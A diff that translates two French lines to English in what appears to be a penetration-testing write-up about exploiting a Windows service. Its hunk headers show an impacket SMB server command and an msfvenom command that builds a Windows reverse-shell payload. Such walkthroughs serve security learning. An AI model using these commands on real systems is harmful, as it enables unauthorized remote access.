@@ -257,7 +257,7 @@ impacket-smbserver smbFolder $(pwd) -smb2support
 * We transfer it:
 
     <figure><img src="../../../.gitbook/assets/Pasted image 20231221193535.png" alt=""><figcaption></figcaption></figure>
-*   Voici le nouveau script :
+*   Updated script:
 
     ```python
     #!/usr/bin/python3
@@ -358,7 +358,7 @@ msfvenom -p windows/shell_reverse_tcp --platform windows -a x86 LHOST=192.168.71
 
 <figure><img src="../../../.gitbook/assets/Pasted image 20231221224519.png" alt="" width="563"><figcaption></figcaption></figure>
 
-* Voici le nouveau script :
+* Updated script:
 
 ```python
 #!/usr/bin/python3
